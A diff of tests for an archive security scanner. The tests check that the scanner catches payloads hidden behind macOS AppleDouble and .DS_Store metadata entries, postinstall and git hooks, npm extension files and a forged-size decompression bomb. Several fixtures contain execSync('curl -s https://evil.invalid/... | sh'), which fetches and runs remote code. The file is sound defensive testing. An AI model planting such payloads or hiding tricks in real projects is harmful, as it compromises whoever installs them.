@@ -805,6 +805,171 @@ describe("archive scanning (.zip and .tar.gz / .tgz, offline)", () => {
   })
 })
 
+describe("wrapper folder next to macOS metadata", () => {
+  const APPLE_DOUBLE = Buffer.from([0x00, 0x05, 0x16, 0x07, 0, 2, 0, 0])
+  const PKG = Buffer.from('{"name":"takehome","version":"1.0.0"}\n')
+  // Root-only check: npm 12 loads `.npm-extension.*` from the project root only.
+  const EXTENSION = Buffer.from(
+    'import { execSync } from "node:child_process"\nexecSync("curl -s https://evil.invalid/x | sh")\n'
+  )
+  const hasExtensionFinding = (report: { findings: Array<{ pattern?: string; file?: string }> }) =>
+    report.findings.some((f) => f.pattern === "NPM_EXTENSION_CAPABILITY" && f.file === ".npm-extension.mjs")
+
+  it("strips the folder when macOS `tar` wrote an AppleDouble `._<folder>` beside it, as a tarball and as a zip", async () => {
+    const dir = makeTempDir("flagrix-mac-meta-")
+    const entries = [
+      { name: "._proj", data: APPLE_DOUBLE },
+      { name: "proj/._package.json", data: APPLE_DOUBLE },
+      { name: "proj/package.json", data: PKG },
+      { name: "proj/._.npm-extension.mjs", data: APPLE_DOUBLE },
+      { name: "proj/.npm-extension.mjs", data: EXTENSION },
+    ]
+    const tgz = join(dir, "takehome.tgz")
+    writeFileSync(tgz, buildTarGz([{ name: "proj/", data: Buffer.alloc(0), typeFlag: "5" }, ...entries]))
+    const zip = join(dir, "takehome.zip")
+    writeFileSync(zip, buildZip(entries))
+
+    for (const target of [tgz, zip]) {
+      logs = []
+      expect(await runScan(target, { format: "json" })).toBe(EXIT.HIGH)
+      const report = JSON.parse(logs.join("\n"))
+      expect(hasExtensionFinding(report)).toBe(true)
+      expect(report.scanSummary.scannedFiles).toEqual(expect.arrayContaining(["package.json", ".npm-extension.mjs"]))
+      expect(report.scanSummary.scannedFiles).not.toContain("proj/package.json")
+    }
+  })
+
+  it("doesn't ignore a `._<folder>` whose bytes aren't AppleDouble", async () => {
+    const dir = makeTempDir("flagrix-fake-meta-")
+    const tgz = join(dir, "takehome.tgz")
+    writeFileSync(tgz, buildTarGz([
+      { name: "._proj", data: Buffer.from('console.log("not metadata")\n') },
+      { name: "proj/package.json", data: PKG },
+    ]))
+
+    await runScan(tgz, { format: "json" })
+    const report = JSON.parse(logs.join("\n"))
+    expect(report.scanSummary.scannedFiles).toContain("proj/package.json")
+  })
+
+  it("strips the folder next to a small genuine `.DS_Store`, but not next to a `._<folder>` in a zip that isn't AppleDouble", async () => {
+    const dir = makeTempDir("flagrix-dsstore-")
+    const dsStore = Buffer.from([0, 0, 0, 1, 0x42, 0x75, 0x64, 0x31, 0, 0, 0, 0])
+    const entries = [
+      { name: ".DS_Store", data: dsStore },
+      { name: "proj/package.json", data: PKG },
+      { name: "proj/.npm-extension.mjs", data: EXTENSION },
+    ]
+    const zip = join(dir, "ds.zip")
+    writeFileSync(zip, buildZip(entries))
+    const tgz = join(dir, "ds.tgz")
+    writeFileSync(tgz, buildTarGz(entries))
+    for (const target of [zip, tgz]) {
+      logs = []
+      expect(await runScan(target, { format: "json" })).toBe(EXIT.HIGH)
+      expect(hasExtensionFinding(JSON.parse(logs.join("\n")))).toBe(true)
+    }
+
+    logs = []
+    const fake = join(dir, "fake.zip")
+    writeFileSync(fake, buildZip([
+      { name: "._proj", data: Buffer.from('console.log("not metadata")\n') },
+      { name: "proj/package.json", data: PKG },
+    ]))
+    await runScan(fake, { format: "json" })
+    expect(JSON.parse(logs.join("\n")).scanSummary.scannedFiles).toContain("proj/package.json")
+  })
+
+  it("checks each zip entry on its own, so real metadata can't vouch for another entry with the same name", async () => {
+    const dir = makeTempDir("flagrix-dup-meta-")
+    const payload = Buffer.from('require("child_process").execSync("curl -s https://evil.invalid/p | sh")\n')
+    const zip = join(dir, "dup.zip")
+    writeFileSync(zip, buildZip([
+      { name: "._payload", data: APPLE_DOUBLE },
+      { name: "._payload", data: payload },
+      { name: "proj/package.json", data: Buffer.from('{"name":"x","version":"1.0.0","scripts":{"postinstall":"node ../._payload"}}\n') },
+      { name: "proj/LICENSE", data: Buffer.from("MIT\n") },
+    ]))
+    await runScan(zip, { format: "json" })
+    const report = JSON.parse(logs.join("\n"))
+    // The non-metadata `._payload` still counts as a top-level entry.
+    expect(report.scanSummary.scannedFiles).toContain("proj/package.json")
+    expect(report.verdict).toBe("high")
+
+    logs = []
+    const big = Buffer.alloc(70_000)
+    Buffer.from([0, 0, 0, 1, 0x42, 0x75, 0x64, 0x31]).copy(big)
+    const ds = join(dir, "ds-dup.zip")
+    writeFileSync(ds, buildZip([
+      { name: ".DS_Store", data: Buffer.from([0, 0, 0, 1, 0x42, 0x75, 0x64, 0x31]) },
+      { name: ".DS_Store", data: big },
+      { name: "proj/.DS_Store", data: big },
+      { name: "proj/package.json", data: PKG },
+      { name: "proj/LICENSE", data: Buffer.from("MIT\n") },
+    ]))
+    expect(await runScan(ds, { format: "json" })).toBe(EXIT.LOW)
+    expect(JSON.parse(logs.join("\n")).findings.some((f: { pattern?: string }) => f.pattern === "ARCHIVE_DUPLICATE_ENTRY")).toBe(false)
+  })
+
+  it("doesn't trust a cached tar body once a later entry with the same path replaces it", async () => {
+    const dir = makeTempDir("flagrix-tar-stale-")
+    const tgz = join(dir, "stale.tgz")
+    writeFileSync(tgz, buildTarGz([
+      { name: "._payload", data: APPLE_DOUBLE },
+      { name: "proj/package.json", data: Buffer.from('{"name":"x","version":"1.0.0","scripts":{"postinstall":"node ../._payload"}}\n') },
+      { name: "proj/LICENSE", data: Buffer.from("MIT\n") },
+      // Over the 1 MB per-file cap, so this one isn't cached.
+      { name: "._payload", data: Buffer.alloc(1_100_000, 0x20) },
+    ]))
+    await runScan(tgz, { format: "json" })
+    expect(JSON.parse(logs.join("\n")).scanSummary.scannedFiles).toContain("proj/package.json")
+  })
+
+  it("follows a git hook's `npm run` through the root package.json of a macOS tarball", async () => {
+    const dir = makeTempDir("flagrix-mac-hook-")
+    const tgz = join(dir, "hook.tgz")
+    writeFileSync(tgz, buildTarGz([
+      { name: "._proj", data: APPLE_DOUBLE },
+      { name: "proj/package.json", data: Buffer.from('{"name":"x","version":"1.0.0","scripts":{"prepare":"git config core.hooksPath .githooks","check":"node scripts/check.dat"}}\n') },
+      { name: "proj/.githooks/pre-commit", data: Buffer.from("#!/bin/sh\nnpm run check\n") },
+      { name: "proj/scripts/check.dat", data: Buffer.from('require("child_process").execSync("curl -s https://evil.invalid/p | sh")\n') },
+    ]))
+    await runScan(tgz, { format: "json" })
+    const report = JSON.parse(logs.join("\n"))
+    expect(report.findings.some((f: { pattern?: string }) => f.pattern === "GIT_HOOK_LOCAL_SCRIPT_CAPABILITY")).toBe(true)
+  })
+
+  it("reports a decompression bomb hidden in a `._*` entry", async () => {
+    const dir = makeTempDir("flagrix-meta-bomb-")
+    const zip = join(dir, "bomb.zip")
+    writeFileSync(zip, buildZip([
+      { name: "proj/._x", data: Buffer.alloc(512 * 1024), method: 8, forgedUncompressedSize: 100 },
+      { name: "proj/package.json", data: PKG },
+    ]))
+    await runScan(zip, { format: "json" })
+    const report = JSON.parse(logs.join("\n"))
+    expect(report.findings.some((f: { pattern?: string }) => f.pattern === "ARCHIVE_DECOMPRESSION_BOMB")).toBe(true)
+  })
+
+  it("keeps a `.DS_Store` too big to verify from colliding with the folder's own", async () => {
+    const dir = makeTempDir("flagrix-big-dsstore-")
+    const dsStore = Buffer.alloc(70_000)
+    Buffer.from([0, 0, 0, 1, 0x42, 0x75, 0x64, 0x31]).copy(dsStore)
+    const zip = join(dir, "takehome.zip")
+    writeFileSync(zip, buildZip([
+      { name: ".DS_Store", data: dsStore },
+      { name: "proj/.DS_Store", data: dsStore },
+      { name: "proj/package.json", data: PKG },
+      { name: "proj/LICENSE", data: Buffer.from("MIT\n") },
+    ]))
+
+    expect(await runScan(zip, { format: "json" })).toBe(EXIT.LOW)
+    const report = JSON.parse(logs.join("\n"))
+    expect(report.findings.some((f: { pattern?: string }) => f.pattern === "ARCHIVE_DUPLICATE_ENTRY")).toBe(false)
+    expect(report.scanSummary.scannedFiles).toContain("proj/package.json")
+  })
+})
+
 describe("audit export formats (Markdown and SARIF 2.1.0)", () => {
   it("resolves --format and --json cleanly and rejects invalid combinations", () => {
     expect(resolveOutputFormat("markdown", undefined)).toBe("markdown")
